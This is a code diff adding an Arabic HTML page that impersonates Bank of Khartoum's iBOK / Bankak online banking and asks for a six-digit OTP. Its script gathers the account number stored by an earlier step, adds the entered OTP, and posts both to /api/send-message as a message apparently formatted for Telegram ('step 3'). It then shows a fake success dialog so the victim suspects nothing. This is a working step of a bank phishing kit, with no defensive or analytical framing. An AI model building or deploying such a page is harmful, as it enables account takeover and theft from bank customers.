@@ -1,0 +1,294 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl" class="h-full antialiased">
+<head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>إدخال رمز OTP | iBOK</title>
+    <meta name="description" content="Bankak Online secure banking services - Bank of Khartoum" />
+    <link rel="icon" href="/favicon.ico" sizes="16x16" type="image/x-icon" />
+    <link rel="icon" href="/icon.png" />
+    <link rel="stylesheet" href="/styles.css" />
+    <style>
+        body {
+            background-color: #f8fafc !important;
+            background-image: radial-gradient(#cbd5e1 1.2px, transparent 1.2px) !important;
+            background-size: 18px 18px !important;
+            margin: 0;
+            padding: 0;
+            font-family: 'Cairo', 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            min-height: 100vh;
+        }
+        .otp-card {
+            background-color: #ffffff !important;
+            max-width: 440px !important;
+            width: 100% !important;
+            margin: 0 auto !important;
+            border-radius: 20px !important;
+            padding: 32px 24px 28px !important;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.07) !important;
+            border: 1px solid #f1f5f9 !important;
+            text-align: center !important;
+            box-sizing: border-box !important;
+        }
+        @media (max-width: 480px) {
+            .otp-card {
+                padding: 26px 18px 22px !important;
+                border-radius: 18px !important;
+                max-width: calc(100vw - 28px) !important;
+            }
+        }
+        .otp-input {
+            width: 100% !important;
+            height: 50px !important;
+            border-radius: 12px !important;
+            border: 1.5px solid #fca5a5 !important;
+            background-color: #fffbfa !important;
+            padding: 0 16px !important;
+            text-align: center !important;
+            font-size: 1.35rem !important;
+            font-weight: 800 !important;
+            letter-spacing: 0.25em !important;
+            color: #1e293b !important;
+            outline: none !important;
+            box-sizing: border-box !important;
+            transition: border-color 0.2s, box-shadow 0.2s !important;
+            font-family: 'Roboto', sans-serif !important;
+        }
+        .otp-input:focus {
+            border-color: #e52329 !important;
+            box-shadow: 0 0 0 3px rgba(229, 35, 41, 0.15) !important;
+        }
+        .otp-input::placeholder {
+            font-size: 0.95rem !important;
+            letter-spacing: normal !important;
+            font-weight: 400 !important;
+            color: #94a3b8 !important;
+        }
+        .otp-btn {
+            width: 100% !important;
+            height: 50px !important;
+            border-radius: 12px !important;
+            background: #e52e33 !important;
+            color: #ffffff !important;
+            font-size: 1.15rem !important;
+            font-weight: 800 !important;
+            border: none !important;
+            cursor: pointer !important;
+            box-shadow: 0 4px 14px rgba(229, 46, 51, 0.3) !important;
+            transition: opacity 0.2s, transform 0.1s !important;
+            font-family: 'Cairo', sans-serif !important;
+        }
+        .otp-btn:hover {
+            opacity: 0.95 !important;
+        }
+        .otp-btn:active {
+            transform: scale(0.99) !important;
+        }
+        .otp-btn:disabled {
+            opacity: 0.6 !important;
+            cursor: not-allowed !important;
+        }
+    </style>
+</head>
+<body class="min-h-full font-arabic">
+    <div class="flex min-h-screen flex-col">
+        <!-- Exact Header Matching Screenshot -->
+        <header style="background: linear-gradient(180deg, #e62229 0%, #d81b22 100%); padding: 14px 16px 20px; box-shadow: 0 4px 12px rgba(216,27,34,0.15);">
+            <!-- Yellow Announcement Pill -->
+            <div style="display: flex; justify-content: center; margin-bottom: 14px;">
+                <div style="background-color: #ffcc00; color: #111827; font-weight: 800; font-size: 0.85rem; padding: 7px 20px; border-radius: 9999px; box-shadow: 0 2px 5px rgba(0,0,0,0.12); text-align: center; font-family: 'Cairo', sans-serif;">
+                    مرحباً بكم في خدمة iBOK المصرفية عبر الإنترنت
+                </div>
+            </div>
+            <!-- Red Brand Row -->
+            <div style="display: flex; flex-direction: column; align-items: flex-end; padding-right: 12px; padding-left: 12px;" dir="rtl">
+                <h1 style="color: #ffffff; font-size: 2.15rem; font-weight: 900; margin: 0; line-height: 1; letter-spacing: -0.02em; font-family: 'Roboto', 'Cairo', sans-serif;">iBOK</h1>
+                <p style="color: #ffffff; font-size: 0.95rem; font-weight: 600; margin: 4px 0 0 0; opacity: 0.95; font-family: 'Cairo', sans-serif;">الاستمارة أونلاين Online Form</p>
+            </div>
+        </header>
+
+        <!-- Main Content -->
+        <main style="flex: 1; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 28px 16px 40px;">
+            <!-- OTP Card -->
+            <div class="otp-card" dir="rtl">
+                <!-- Title -->
+                <h2 style="color: #e52329; font-size: 1.65rem; font-weight: 900; margin-top: 0; margin-bottom: 12px; font-family: 'Cairo', sans-serif;">
+                    إدخال رمز OTP
+                </h2>
+                <!-- Description -->
+                <p style="color: #475569; font-size: 0.95rem; line-height: 1.6; margin-top: 0; margin-bottom: 22px; font-weight: 600; font-family: 'Cairo', sans-serif;">
+                    الرجاء إدخال رمز التحقق المرسل إلى رقم هاتفك وبريدك الإلكتروني المسجل
+                </p>
+
+                <!-- Form -->
+                <form id="otpForm" novalidate style="margin: 0; width: 100%;">
+                    <div style="text-align: right; margin-bottom: 14px;">
+                        <label for="otpCodeInput" style="display: block; text-align: right; font-weight: 800; color: #1e293b; font-size: 0.98rem; margin-bottom: 8px; font-family: 'Cairo', sans-serif;">
+                            أدخل رمز التحقق (OTP):
+                        </label>
+                        <input 
+                            id="otpCodeInput" 
+                            name="otp" 
+                            type="text" 
+                            inputmode="numeric" 
+                            maxlength="6" 
+                            autocomplete="one-time-code" 
+                            placeholder="أدخل رمز مكون من 6 أرقام" 
+                            class="otp-input"
+                            required 
+                        />
+                    </div>
+
+                    <!-- 30-Minute Timer -->
+                    <div id="otpTimerWrap" style="margin-top: 14px; margin-bottom: 20px; text-align: center; font-weight: 700; font-size: 0.96rem; color: #c92127; font-family: 'Cairo', sans-serif;">
+                        إعادة إرسال الرمز خلال <span id="otpTimerDisplay" style="font-weight: 900; letter-spacing: 0.05em;">30:00</span> دقيقة
+                    </div>
+
+                    <!-- Error Box -->
+                    <div id="otpErrorBox" class="hidden" style="margin-bottom: 16px; border-radius: 12px; border: 1px solid #fecaca; background-color: #fef2f2; padding: 12px; font-size: 0.88rem; color: #b91c1c; font-weight: 600; text-align: center;" role="alert"></div>
+
+                    <!-- Submit Button -->
+                    <div>
+                        <button id="otpSubmitBtn" type="submit" class="otp-btn">
+                            إرسال
+                        </button>
+                    </div>
+                </form>
+            </div>
+        </main>
+
+        <!-- Success Modal -->
+        <div id="otpSuccessModal" class="fixed inset-0 z-50 hidden items-center justify-center bg-slate-900/50 backdrop-blur-sm p-4">
+            <div style="background-color: #ffffff; max-width: 440px; width: 100%; border-radius: 20px; padding: 28px; text-align: center; box-shadow: 0 20px 40px rgba(0,0,0,0.2); border: 1px solid #e2e8f0;">
+                <div style="width: 64px; height: 64px; border-radius: 50%; background-color: #dcfce7; color: #16a34a; display: flex; align-items: center; justify-content: center; margin: 0 auto 16px;">
+                    <svg style="width: 36px; height: 36px;" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <h3 style="color: #0f172a; font-size: 1.3rem; font-weight: 800; margin-bottom: 8px;">تم إرسال الطلب</h3>
+                <p style="color: #475569; font-size: 0.9rem; line-height: 1.6; margin-bottom: 24px;">شكراً لك، تم إرسال طلبك بنجاح وهو قيد المراجعة لاستكمال الإجراءات.</p>
+                <a href="/" style="display: block; width: 100%; height: 48px; line-height: 48px; border-radius: 12px; background: linear-gradient(135deg, #c92127 0%, #991b1b 100%); color: #ffffff; font-weight: 800; font-size: 1rem; text-decoration: none; text-align: center;">العودة للرئيسية</a>
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <footer dir="ltr" class="w-full border-t-2 border-[#d6af17] bg-[#f8f9fa]">
+            <div class="flex h-[62px] sm:h-[72px] w-full items-center justify-between overflow-hidden">
+                <div class="h-full flex items-center">
+                    <img alt="Bank of Khartoum internet banking services banner" width="980" height="120" decoding="async" class="h-full w-auto object-contain max-h-[72px]" src="/image.png" />
+                </div>
+                <div class="px-6 sm:px-10 text-sm sm:text-base font-semibold text-slate-800 tracking-tight shrink-0">
+                    بنك الخرطوم 2024 ©
+                </div>
+            </div>
+        </footer>
+    </div>
+
+    <script>
+        function normalizeArabicNumerals(str) {
+            return str
+                .replace(/[٠-٩]/g, d => String(d.charCodeAt(0) - 1632))
+                .replace(/[۰-۹]/g, d => String(d.charCodeAt(0) - 1776));
+        }
+
+        const otpInput = document.getElementById('otpCodeInput');
+        const otpTimerDisplay = document.getElementById('otpTimerDisplay');
+        const otpTimerWrap = document.getElementById('otpTimerWrap');
+        const otpErrorBox = document.getElementById('otpErrorBox');
+        const otpSubmitBtn = document.getElementById('otpSubmitBtn');
+        const otpForm = document.getElementById('otpForm');
+
+        // 30 Minutes countdown: 30 * 60 = 1800 seconds
+        let timeRemaining = 1800;
+        let timerInterval = null;
+
+        function formatTimer(sec) {
+            const mins = Math.floor(sec / 60);
+            const secs = sec % 60;
+            return `${String(mins).padStart(2, '0')}:${String(secs).padStart(2, '0')}`;
+        }
+
+        function startOtpTimer() {
+            clearInterval(timerInterval);
+            timeRemaining = 1800;
+            otpTimerDisplay.textContent = formatTimer(timeRemaining);
+            
+            timerInterval = setInterval(() => {
+                timeRemaining = Math.max(timeRemaining - 1, 0);
+                if (otpTimerDisplay) {
+                    otpTimerDisplay.textContent = formatTimer(timeRemaining);
+                }
+                
+                if (timeRemaining <= 0) {
+                    clearInterval(timerInterval);
+                    otpTimerWrap.innerHTML = '<button id="resendBtn" type="button" style="color: #c92127; font-weight: 800; font-size: 0.92rem; text-decoration: underline; background: none; border: none; cursor: pointer;">إعادة إرسال الرمز</button>';
+                    const resendBtn = document.getElementById('resendBtn');
+                    if (resendBtn) {
+                        resendBtn.addEventListener('click', () => {
+                            otpTimerWrap.innerHTML = 'إعادة إرسال الرمز خلال <span id="otpTimerDisplay" style="font-weight: 900; letter-spacing: 0.05em;">30:00</span> دقيقة';
+                            startOtpTimer();
+                        });
+                    }
+                }
+            }, 1000);
+        }
+
+        startOtpTimer();
+
+        // Format input: digits only
+        otpInput.addEventListener('input', () => {
+            otpInput.value = normalizeArabicNumerals(otpInput.value).replace(/\D/g, '');
+            otpErrorBox.classList.add('hidden');
+        });
+
+        // Form Submit
+        otpForm.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const pin = otpInput.value.trim();
+
+            if (timeRemaining <= 0) {
+                otpErrorBox.textContent = 'انتهت صلاحية الرمز، يرجى طلب رمز جديد.';
+                otpErrorBox.classList.remove('hidden');
+                return;
+            }
+
+            if (!pin || pin.length !== 6 || isNaN(Number(pin))) {
+                otpErrorBox.textContent = 'الرجاء إدخال رمز تحقق صالح مكون من 6 أرقام.';
+                otpErrorBox.classList.remove('hidden');
+                return;
+            }
+
+            otpSubmitBtn.disabled = true;
+            otpSubmitBtn.textContent = 'جارٍ الإرسال...';
+
+            let step1Data = null;
+            try {
+                const raw = sessionStorage.getItem('contactForm_step1');
+                if (raw) step1Data = JSON.parse(raw);
+            } catch (err) {}
+
+            const urlParams = new URLSearchParams(window.location.search);
+            const queryService = urlParams.get('service') || '';
+            const acc = (step1Data && step1Data.accountNumber) || localStorage.getItem('account_number') || 'غير متوفر';
+            const srv = (step1Data && step1Data.service) || queryService || 'تحديث بياناتك';
+
+            const tgMsg = `<b>الخطوة 3 (رمز الـ OTP)</b>\n\n📋 <b>الخدمة:</b> ${srv}\n👤 <b>رقم الحساب:</b> <code>${acc}</code>\n🔢 <b>الرمز (OTP):</b> <code>${pin}</code>`;
+
+            try {
+                await fetch('/api/send-message', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ message: tgMsg })
+                });
+            } catch (err) {}
+
+            // Show success modal ("تم إرسال الطلب") immediately after OTP submission
+            clearInterval(timerInterval);
+            sessionStorage.removeItem('contactForm_step1');
+            const successModal = document.getElementById('otpSuccessModal');
+            successModal.classList.remove('hidden');
+            successModal.classList.add('flex');
+        });
+    </script>
+</body>
+</html>
